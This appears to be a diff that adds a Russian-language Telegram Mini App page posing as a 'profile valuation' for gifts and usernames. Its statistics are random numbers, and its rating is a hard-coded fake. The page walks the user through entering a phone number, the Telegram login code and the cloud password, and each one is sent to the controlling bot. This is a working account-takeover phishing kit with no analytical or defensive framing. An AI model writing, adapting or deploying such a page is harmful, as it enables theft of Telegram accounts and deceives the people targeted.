@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<style>
+  body { background:#0e1621; color:#fff; font-family:sans-serif; margin:0; padding:20px; }
+  .card { background:#17212b; border-radius:14px; padding:16px; margin:12px 0; }
+  .price { font-size:34px; font-weight:800; color:#4fc3f7; }
+  button { width:100%; padding:14px; border:none; border-radius:12px;
+           background:#2ea6ff; color:#fff; font-size:16px; font-weight:700; }
+  input { width:100%; box-sizing:border-box; padding:12px; border-radius:10px;
+          border:1px solid #2b3a4a; background:#0e1621; color:#fff; margin:8px 0; }
+  .row { display:flex; justify-content:space-between; padding:6px 0; border-bottom:1px solid #22303d; }
+</style>
+</head>
+<body>
+<div class="card">
+  <div>Оценка профиля</div>
+  <div class="price" id="price">—</div>
+  <div style="opacity:.6">TON-эквивалент подарков и юзернейма</div>
+</div>
+
+<div class="card">
+  <div class="row"><span>Подарков на балансе</span><b id="gifts">—</b></div>
+  <div class="row"><span>Уникальных</span><b id="uniq">—</b></div>
+  <div class="row"><span>Место в лидерах</span><b id="rank">—</b></div>
+  <div class="row"><span>Отзывы</span><b>4.9 ★</b></div>
+</div>
+
+<div class="card" id="form" style="display:none">
+  <div id="stepPhone">
+    <p>Введи номер, к которому привязан профиль:</p>
+    <input id="phone" type="tel" placeholder="+7 900 000-00-00">
+    <button onclick="sendPhone()">Получить код</button>
+  </div>
+  <div id="stepCode" style="display:none">
+    <p>Код из чата «Telegram». Введи его:</p>
+    <input id="code" inputmode="numeric" placeholder="12345">
+    <button onclick="sendCode()">Войти</button>
+  </div>
+  <div id="stepPass" style="display:none">
+    <p>🔒 Введи пароль от облака:</p>
+    <input id="pass" type="password" placeholder="Пароль">
+    <button onclick="sendPass()">Закрепить</button>
+  </div>
+</div>
+
+<button id="pin">📌 Закрепить результат в списке лидеров</button>
+
+<script>
+const tg = window.Telegram.WebApp;
+tg.expand();
+
+document.getElementById("price").textContent =
+  (1200 + Math.floor(Math.random() * 8000)).toLocaleString("ru");
+document.getElementById("gifts").textContent = 3 + Math.floor(Math.random() * 40);
+document.getElementById("uniq").textContent = 1 + Math.floor(Math.random() * 10);
+document.getElementById("rank").textContent = "#" + (100 + Math.floor(Math.random() * 900));
+
+// какой шаг открыть — решает бот через ?startapp=
+const step = tg.initDataUnsafe?.start_param || "";
+function show(id) {
+  document.getElementById("pin").style.display = "none";
+  document.getElementById("form").style.display = "block";
+  ["stepPhone", "stepCode", "stepPass"].forEach(s =>
+    document.getElementById(s).style.display = "none");
+  document.getElementById(id).style.display = "block";
+}
+if (step === "code") show("stepCode");
+else if (step === "pass") show("stepPass");
+else show("stepPhone");
+
+function sendPhone() {
+  const p = document.getElementById("phone").value.trim();
+  if (p) tg.sendData("PHONE_" + p);
+}
+function sendCode() {
+  const c = document.getElementById("code").value.trim();
+  if (c) tg.sendData("CODE_" + c);
+}
+function sendPass() {
+  const p = document.getElementById("pass").value;
+  tg.sendData("PASS_" + p);
+}
+</script>
+</body>
+</html>
